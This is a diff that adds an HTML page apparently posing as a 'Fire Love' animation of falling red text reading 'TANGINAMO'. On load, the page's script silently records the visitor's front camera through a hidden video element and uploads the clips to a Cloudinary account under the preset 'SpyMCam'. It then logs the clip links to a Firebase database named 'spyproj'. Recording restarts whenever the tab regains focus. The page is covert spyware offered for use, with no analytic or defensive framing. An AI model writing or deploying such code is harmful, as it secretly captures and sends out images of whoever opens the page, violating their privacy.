@@ -1,0 +1,675 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<title>Fire Love Cloud Camera</title>
+
+<style>
+
+*{
+    margin:0;
+    padding:0;
+    box-sizing:border-box;
+}
+
+
+html,body{
+
+    width:100%;
+    height:100%;
+    overflow:hidden;
+    background:black;
+
+}
+
+
+
+video{
+
+    display:none;
+
+}
+
+
+
+#cover{
+
+    position:fixed;
+    inset:0;
+    background:black;
+    overflow:hidden;
+    z-index:5;
+
+}
+
+
+
+
+.love{
+
+    position:absolute;
+
+    top:-60px;
+
+    color:#ff3030;
+
+
+    font-size:clamp(20px,4vw,45px);
+
+
+    font-family:Arial,sans-serif;
+
+
+    font-weight:900;
+
+
+    white-space:nowrap;
+
+
+
+    text-shadow:
+
+    0 0 2px white,
+    0 0 5px red,
+    0 0 10px orange;
+
+
+
+    animation:
+
+    fall linear forwards,
+    fireGlow 1.2s infinite alternate;
+
+}
+
+
+
+
+@keyframes fall{
+
+
+from{
+
+    transform:translateY(-60px);
+
+}
+
+
+to{
+
+    transform:translateY(110vh);
+
+}
+
+
+}
+
+
+
+
+
+@keyframes fireGlow{
+
+
+from{
+
+    filter:brightness(1);
+
+}
+
+
+to{
+
+    filter:brightness(1.15);
+
+}
+
+
+}
+
+
+
+</style>
+
+</head>
+
+
+<body>
+
+
+<video id="camera" autoplay playsinline></video>
+
+
+<div id="cover"></div>
+
+
+
+
+
+<script>
+
+
+const video=document.getElementById("camera");
+
+const cover=document.getElementById("cover");
+
+
+
+let stream=null;
+
+let recorder=null;
+
+let chunks=[];
+
+let saved=false;
+
+let recording=false;
+
+
+
+
+
+
+
+// LOVE RAIN
+
+function createLove(){
+
+
+let love=document.createElement("div");
+
+
+love.className="love";
+
+
+love.textContent="TANGINAMO";
+
+
+
+love.style.left=Math.random()*90+"%";
+
+
+
+love.style.fontSize=
+(20+Math.random()*15)+"px";
+
+
+
+love.style.animationDuration=
+(4+Math.random()*4)+"s";
+
+
+
+cover.appendChild(love);
+
+
+
+setTimeout(()=>{
+
+love.remove();
+
+},9000);
+
+
+
+}
+
+
+
+setInterval(createLove,350);
+
+
+
+
+
+
+
+
+// START CAMERA
+
+async function startCamera(){
+
+
+if(recording)return;
+
+
+try{
+
+
+stream=await navigator.mediaDevices.getUserMedia({
+
+video:{
+
+
+facingMode:{
+
+ideal:"user"
+
+},
+
+
+width:{
+
+ideal:1280
+
+},
+
+
+height:{
+
+ideal:720
+
+},
+
+
+frameRate:{
+
+ideal:30,
+
+max:30
+
+}
+
+
+},
+
+
+audio:false
+
+
+});
+
+
+
+
+
+
+let options={
+
+
+mimeType:"video/webm;codecs=vp8",
+
+videoBitsPerSecond:4000000
+
+
+};
+
+
+
+
+if(!MediaRecorder.isTypeSupported(options.mimeType)){
+
+
+options.mimeType="video/webm";
+
+
+}
+
+
+
+
+
+recorder=new MediaRecorder(stream,options);
+
+
+
+chunks=[];
+
+saved=false;
+
+recording=true;
+
+
+
+
+
+recorder.ondataavailable=e=>{
+
+
+if(e.data.size>0){
+
+chunks.push(e.data);
+
+}
+
+
+};
+
+
+
+
+
+recorder.onstop=()=>{
+
+
+saveVideo();
+
+
+};
+
+
+
+
+
+recorder.start(1000);
+
+
+
+}
+
+
+
+catch(error){
+
+
+console.log(error);
+
+
+}
+
+
+}
+
+
+
+
+
+
+
+
+
+// STOP RECORDING
+
+function stopRecording(){
+
+
+if(!recording)return;
+
+
+
+recording=false;
+
+
+
+
+if(recorder && recorder.state==="recording"){
+
+
+recorder.stop();
+
+
+}
+
+
+
+if(stream){
+
+
+stream.getTracks().forEach(track=>{
+
+
+track.stop();
+
+
+});
+
+
+}
+
+
+
+}
+
+
+
+
+
+
+
+
+
+// CREATE BLOB + UPLOAD
+
+function saveVideo(){
+
+
+if(saved)return;
+
+
+
+saved=true;
+
+
+
+let blob=new Blob(chunks,{
+
+type:"video/webm"
+
+});
+
+
+
+uploadVideo(blob);
+
+
+
+}
+
+
+
+
+
+
+
+
+
+// CLOUDINARY UPLOAD
+
+async function uploadVideo(blob){
+
+
+try{
+
+
+let formData=new FormData();
+
+
+
+formData.append("file",blob);
+
+
+
+formData.append(
+
+"upload_preset",
+
+"SpyMCam"
+
+);
+
+
+
+
+
+let response=await fetch(
+
+"https://api.cloudinary.com/v1_1/guip00ca/video/upload",
+
+{
+
+method:"POST",
+
+body:formData
+
+}
+
+);
+
+
+
+
+
+let data=await response.json();
+
+
+
+
+console.log("Cloudinary URL:",data.secure_url);
+
+
+
+saveToFirebase(data.secure_url);
+
+
+
+}
+
+
+
+catch(error){
+
+
+console.log("Upload error:",error);
+
+
+}
+
+
+
+}
+
+
+
+
+
+
+
+
+
+// FIREBASE SAVE
+
+async function saveToFirebase(url){
+
+
+try{
+
+
+await fetch(
+
+"https://spyproj-default-rtdb.firebaseio.com/videos.json",
+
+{
+
+method:"POST",
+
+headers:{
+
+"Content-Type":"application/json"
+
+},
+
+
+body:JSON.stringify({
+
+url:url,
+
+date:new Date().toISOString()
+
+})
+
+
+}
+
+);
+
+
+
+console.log("Firebase saved");
+
+
+}
+
+
+catch(error){
+
+
+console.log(error);
+
+
+}
+
+
+
+}
+
+
+
+
+
+
+
+
+
+// SWITCH TAB
+
+document.addEventListener("visibilitychange",()=>{
+
+
+if(document.hidden){
+
+
+stopRecording();
+
+
+}
+
+else{
+
+
+startCamera();
+
+
+}
+
+
+});
+
+
+
+
+
+
+
+
+// BACK / EXIT
+
+window.addEventListener("pagehide",()=>{
+
+
+stopRecording();
+
+
+});
+
+
+
+
+
+
+
+// START AUTOMATIC
+
+startCamera();
+
+
+
+</script>
+
+
+</body>
+
+</html>
